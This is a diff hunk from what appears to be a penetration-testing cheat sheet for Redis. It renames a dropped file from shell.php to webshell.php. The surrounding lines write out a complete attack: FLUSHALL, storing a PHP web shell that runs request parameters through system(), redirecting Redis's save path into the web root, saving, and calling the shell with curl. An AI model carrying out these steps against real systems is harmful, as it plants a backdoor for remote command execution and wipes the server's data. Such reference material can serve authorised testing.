@@ -50,11 +50,11 @@ CONFIG SET dir <WEBROOT>/images
 # Webshell (if webroot writable)
 flushall
 set shell '<?php system($_REQUEST["cmd"]); ?>'
-config set dbfilename shell.php
+config set dbfilename webshell.php
 config set dir <WEBROOT>/<LOCATION>
 save
 
-curl -o- http://<TARGET>/<LOCATION>/shell.php?cmd=whoami
+curl -o- http://<TARGET>/<LOCATION>/webshell.php?cmd=whoami
 ```
 
 ## SSH Key Injection
